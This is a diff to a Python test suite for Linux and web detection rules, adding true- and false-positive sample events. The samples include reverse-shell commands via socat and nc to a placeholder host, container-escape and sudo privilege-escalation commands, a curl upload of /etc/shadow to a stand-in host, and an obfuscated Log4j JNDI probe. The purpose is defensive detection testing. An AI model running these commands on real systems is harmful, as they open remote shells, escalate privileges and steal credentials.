@@ -281,26 +281,37 @@ def run_fp_balance_tests(rules: Dict[str, Dict[str, Any]]) -> None:
     check(rs1, "FP loopback dev/tcp probe", {"Image": "/bin/bash", "CommandLine": "exec 3<>/dev/tcp/127.0.0.1/8080"}, rs1_c, False)
 
     rs2 = "proc_creation_lnx_revshell_pipe_netcat_socat_tls.yml"
-    rs2_c = lambda v: (v["selection_fifo_cmd"] and v["selection_fifo_net"] and v["selection_fifo_shell"]) or (v["selection_nc_img"] and v["selection_nc_exec"]) or (v["selection_socat_img"] and v["selection_socat_net"] and v["selection_socat_exec"]) or (v["selection_openssl_client"] and v["selection_pipe_shell"]) or (v["selection_telnet_relay"] and v["selection_pipe_shell"])
+    rs2_c = lambda v: (v["selection_fifo_cmd"] and v["selection_fifo_net"] and v["selection_fifo_shell"]) or v["selection_mkfifo_tmp_standalone"] or (v["selection_nc_img"] and v["selection_nc_exec"]) or (v["selection_socat_img"] and v["selection_socat_net"] and v["selection_socat_exec"]) or (v["selection_openssl_client"] and v["selection_pipe_shell"]) or (v["selection_telnet_relay"] and v["selection_pipe_shell"])
     check(rs2, "TP socat TCP+EXEC", {"Image": "/usr/bin/socat", "CommandLine": "socat TCP:198.51.100.1:4444 EXEC:/bin/sh,pty"}, rs2_c, True)
+    check(rs2, "TP nc attached -e/bin/sh", {"Image": "/usr/bin/nc", "CommandLine": "nc 198.51.100.1 4444 -e/bin/sh"}, rs2_c, True)
+    check(rs2, "TP standalone mkfifo /tmp/f", {"Image": "/usr/bin/mkfifo", "CommandLine": "mkfifo /tmp/f"}, rs2_c, True)
     check(rs2, "FP nc port check", {"Image": "/usr/bin/nc", "CommandLine": "nc -zv 10.0.0.5 443"}, rs2_c, False)
 
     # --- Domain 3: Privilege Escalation ---
     pe1 = "proc_creation_lnx_privesc_container_escape_ns_mount.yml"
-    pe1_c = lambda v: ((v["selection_nsenter_pid1"] and v["selection_nsenter_ns_flags"]) or v["selection_debugfs_disk"] or v["selection_cgroup_core_escape"] or v["selection_mount_host_chroot"] or v["selection_lxd_priv_escape"]) and not v["filter_main_systemd_maint"]
-    check(pe1, "TP nsenter -t 1 -m", {"ParentImage": "/bin/sh", "Image": "/usr/bin/nsenter", "CommandLine": "nsenter -t 1 -m -u -i -n -p /bin/sh"}, pe1_c, True)
+    pe1_c = lambda v: ((v["selection_nsenter_pid1"] and v["selection_nsenter_ns_flags"]) or (v["selection_mount_host_dev"] and v["selection_mount_escape_target"]) or v["selection_chroot_host"] or v["selection_debugfs_disk"] or v["selection_cgroup_core_escape"] or v["selection_lxd_priv_escape"]) and not v["filter_main_systemd_maint"]
+    check(pe1, "TP nsenter attached -t1 -muinp", {"ParentImage": "/bin/sh", "Image": "/usr/bin/nsenter", "CommandLine": "nsenter -t1 -muinp /bin/sh"}, pe1_c, True)
+    check(pe1, "TP separate mount /dev/sda1 /mnt", {"ParentImage": "/bin/sh", "Image": "/usr/bin/mount", "CommandLine": "mount /dev/sda1 /mnt"}, pe1_c, True)
+    check(pe1, "TP separate chroot /mnt /bin/sh", {"ParentImage": "/bin/sh", "Image": "/usr/sbin/chroot", "CommandLine": "chroot /mnt /bin/sh"}, pe1_c, True)
     check(pe1, "FP kubelet nsenter", {"ParentImage": "/usr/bin/kubelet", "Image": "/usr/bin/nsenter", "CommandLine": "nsenter -t 1 -m /bin/mount"}, pe1_c, False)
 
     pe3 = "proc_creation_lnx_privesc_sudo_polkit_mac_bypass.yml"
-    pe3_c = lambda v: v["selection_sudo_cve_chroot"] or v["selection_sudo_cve_uid"] or (v["selection_env_hijack_key"] and v["selection_env_hijack_path"]) or (v["selection_pkexec_img"] and ((v["selection_service_parent"] and not v["filter_main_legit_sudo_root"]) or v["selection_pkexec_susp_cmd"])) or v["selection_aa_exec"] or v["selection_doas_service"]
-    check(pe3, "TP sudo -R chroot CVE", {"Image": "/usr/bin/sudo", "CommandLine": "sudo -R /tmp/woot id"}, pe3_c, True)
+    pe3_c = lambda v: v["selection_sudo_cve_chroot"] or v["selection_sudo_cve_uid"] or (v["selection_env_hijack_wrapper"] and v["selection_env_hijack_key"] and v["selection_env_hijack_path"]) or (v["selection_pkexec_img"] and ((v["selection_service_parent"] and not v["filter_main_legit_sudo_root"]) or v["selection_pkexec_susp_cmd"])) or v["selection_aa_exec"] or v["selection_doas_service"]
+    check(pe3, "TP sudo attached -R/tmp/woot", {"Image": "/usr/bin/sudo", "CommandLine": "sudo -R/tmp/woot id"}, pe3_c, True)
+    check(pe3, "TP sudo LD_PRELOAD=/tmp/x.so", {"Image": "/usr/bin/sudo", "CommandLine": "sudo LD_PRELOAD=/tmp/x.so find"}, pe3_c, True)
     check(pe3, "FP normal sudo -u app", {"Image": "/usr/bin/sudo", "CommandLine": "sudo -u app /usr/bin/id"}, pe3_c, False)
 
     # --- Domain 4: Data Exfiltration ---
     ex1 = "proc_creation_lnx_exfil_database_dump_staging.yml"
-    ex1_c = lambda v: (v["selection_db_dump_img"] or v["selection_redis_sqlite_dump"]) and v["selection_susp_dest"] and not v["filter_main_backup_cron"]
-    check(ex1, "TP mysqldump to /var/www", {"ParentImage": "/bin/bash", "User": "www-data", "Image": "/usr/bin/mysqldump", "CommandLine": "mysqldump --all-databases > /var/www/html/db.sql"}, ex1_c, True)
-    check(ex1, "FP cron backup pg_dump", {"ParentImage": "/usr/sbin/cron", "User": "postgres", "Image": "/usr/bin/pg_dump", "CommandLine": "pg_dump db > /tmp/nightly.sql"}, ex1_c, False)
+    ex1_c = lambda v: (((v["selection_db_dump_img"] and v["selection_db_output_flag"]) or v["selection_redis_sqlite_dump"] or v["selection_shell_wrapper"]) and v["selection_susp_dest"]) and not v["filter_main_backup_cron"]
+    check(ex1, "TP real execve mysqldump -r/var/www/db.sql", {"ParentImage": "/bin/bash", "User": "www-data", "Image": "/usr/bin/mysqldump", "CommandLine": "mysqldump -r/var/www/html/db.sql mydb"}, ex1_c, True)
+    check(ex1, "TP real execve sh -c mysqldump > /var/www", {"ParentImage": "/usr/sbin/php-fpm", "User": "www-data", "Image": "/bin/sh", "CommandLine": "sh -c mysqldump --all-databases > /var/www/html/db.sql"}, ex1_c, True)
+    check(ex1, "FP cron backup pg_dump -f /tmp", {"ParentImage": "/usr/sbin/cron", "User": "postgres", "Image": "/usr/bin/pg_dump", "CommandLine": "pg_dump -f /tmp/nightly.sql db"}, ex1_c, False)
+
+    ex3 = "proc_creation_lnx_exfil_http_upload_and_p2p.yml"
+    ex3_c = lambda v: ((v["selection_curl_upload"] or v["selection_wget_upload"]) and not v["filter_main_loopback"]) or v["selection_p2p_send"] or v["selection_public_drop"]
+    check(ex3, "TP curl attached -T/etc/shadow", {"Image": "/usr/bin/curl", "CommandLine": "curl -T/etc/shadow http://example.invalid/up"}, ex3_c, True)
+    check(ex3, "FP curl -d @file to localhost", {"Image": "/usr/bin/curl", "CommandLine": "curl -d @/tmp/req.json http://127.0.0.1:8080/api"}, ex3_c, False)
 
     ex4 = "proc_creation_lnx_exfil_cloud_sync_and_k8s_cp.yml"
     ex4_c = lambda v: ((v["selection_rclone_img"] or (v["selection_rclone_renamed_subcmd"] and v["selection_rclone_renamed_flags"])) or (v["selection_cloud_cli_img"] and v["selection_cloud_cli_upload"] and v["selection_cloud_cli_staged"]) or v["selection_kubectl_cp"]) and not v["filter_main_backup_cron"]
@@ -331,8 +342,20 @@ def run_fp_balance_tests(rules: Dict[str, Dict[str, Any]]) -> None:
     dns_ssrf = "net_dns_ssrf_rebinding_and_webhook_inspectors.yml"
     dns_ssrf_c = lambda v: v["selection_dns_rebinding"] or v["selection_wildcard_ip_ssrf"] or v["selection_webhook_inspectors_sub"] or v["selection_webhook_inspectors_apex"]
     check(dns_ssrf, "TP rbndr.us DNS rebinding", {"query": "7f000001.a9fea9fe.rbndr.us"}, dns_ssrf_c, True)
+    check(dns_ssrf, "TP traefik.me wildcard IP", {"query": "127-0-0-1.traefik.me"}, dns_ssrf_c, True)
     check(dns_ssrf, "TP webhook.site apex", {"query": "webhook.site"}, dns_ssrf_c, True)
     check(dns_ssrf, "FP normal domain", {"query": "registry.npmjs.org"}, dns_ssrf_c, False)
+
+    dns_tun = "net_dns_public_tunnel_and_reverse_proxy.yml"
+    dns_tun_c = lambda v: v["selection_ngrok_cloudflare_ms"] or v["selection_public_tunnels_intl"] or v["selection_domestic_frp_tunnels"] or v["selection_tunnel_apex"]
+    check(dns_tun, "TP VSCode devtunnel", {"query": "abc.devtunnels.ms"}, dns_tun_c, True)
+    check(dns_tun, "TP SakuraFRP natfrp.cloud", {"query": "cn-hk.natfrp.cloud"}, dns_tun_c, True)
+    check(dns_tun, "FP normal microsoft domain", {"query": "update.code.visualstudio.com"}, dns_tun_c, False)
+
+    web2 = "web_jndi_expression_and_rce_uri_probes.yml"
+    web2_c = lambda v: v["selection_jndi_rce"] or v["selection_java_expr_rce"] or v["selection_php_cgi_rce"]
+    check(web2, "TP obfuscated Log4j lookup in URI", {"cs-uri": "/search?q=${${lower:j}ndi:ldap://example.invalid/a}"}, web2_c, True)
+    check(web2, "FP normal search query", {"cs-uri": "/search?q=java+tutorial"}, web2_c, False)
 
     web3 = "web_exposed_actuator_and_admin_endpoints.yml"
     web3_c = lambda v: v["selection_high_risk_uris"] and not v["filter_main_internal_client"]
